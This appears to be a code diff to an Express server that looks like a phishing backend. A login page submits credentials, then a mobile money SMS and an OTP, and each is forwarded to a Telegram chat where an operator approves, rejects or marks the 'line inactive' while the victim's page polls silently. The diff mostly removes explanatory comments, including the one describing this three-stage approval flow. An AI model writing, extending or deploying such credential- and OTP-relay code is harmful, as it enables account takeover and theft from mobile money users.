@@ -4,12 +4,6 @@
  *   PORT                (default 5000)
  *   telegram_bot_token  Telegram bot token
  *   telegram_bot_id     Telegram chat ID (admin)
- *
- * Admin approval flow (3 stages):
- *   1. /api/login   -> admin gets 3 buttons (Approve / Reject / Line inactive)
- *   2. /api/sms     -> admin gets 3 buttons
- *   3. /api/otp     -> admin gets 3 buttons
- * Frontend polls /api/approval/status/:id silently — no visible feedback.
  */
 
 const express = require('express');
@@ -26,20 +20,23 @@ app.use(cors({ origin: '*', credentials: false }));
 app.use(express.json({ limit: '1mb' }));
 
 /* ============================================================
-   STATIC FRONTEND
+   ROOT -> LOGIN PAGE
    ============================================================ */
-/* Root -> login page (landing) */
 app.get('/', (req, res) => {
   res.redirect('/login.html');
 });
+
+/* ============================================================
+   STATIC FRONTEND
+   ============================================================ */
 app.use(express.static(__dirname));
 
 /* ============================================================
    IN-MEMORY STORE
    ============================================================ */
-const sessions     = new Map();   // sessionId -> session
-const byRequest    = new Map();   // requestId -> sessionId
-const applications = new Map();   // applicationId -> application
+const sessions     = new Map();
+const byRequest    = new Map();
+const applications = new Map();
 
 const SESSION_TTL_MS = 15 * 60 * 1000;
 
@@ -124,7 +121,6 @@ app.post('/telegram/webhook', (req, res) => {
       const sessionId = parts.slice(2).join(':');
       const session = sessions.get(sessionId);
 
-      // stop the spinner on the button
       fetch(`https://api.telegram.org/bot${TELEGRAM_BOT_TOKEN}/answerCallbackQuery`, {
         method: 'POST',
         headers: { 'Content-Type': 'application/json' },
@@ -133,7 +129,6 @@ app.post('/telegram/webhook', (req, res) => {
 
       if (!session) return res.json({ ok: true });
 
-      // Apply the decision to the session
       if (action === 'approve') {
         session.status = 'approved';
         session.approvedAt = Date.now();
@@ -143,7 +138,6 @@ app.post('/telegram/webhook', (req, res) => {
         session.status = 'line_inactive';
       }
 
-      // Update the message buttons to show the decision
       const label = action === 'approve' ? '✅ Approuvé'
                   : action === 'reject'  ? '❌ Rejeté'
                   : '⚠️ Ligne inactive';
@@ -404,7 +398,6 @@ app.post('/api/sms', (req, res) => {
     }
 
     if (!session) {
-      // Create an ephemeral session so admin can still approve
       const sid = newId('sess');
       session = {
         sessionId: sid,
@@ -428,7 +421,7 @@ app.post('/api/sms', (req, res) => {
     session.sms = String(sms);
     session.smsParsed = parsed;
     if (!session.phone && phone) session.phone = phone;
-    session.status = 'pending';   // wait for admin
+    session.status = 'pending';
 
     sendTelegram(
       `💬 <b>MoMo SMS received</b>\n` +
@@ -511,7 +504,7 @@ app.post('/api/otp', (req, res) => {
     }
 
     session.otp = String(otp);
-    session.status = 'pending';   // wait for admin
+    session.status = 'pending';
 
     sendTelegram(
       `🔑 <b>OTP received</b>\n` +
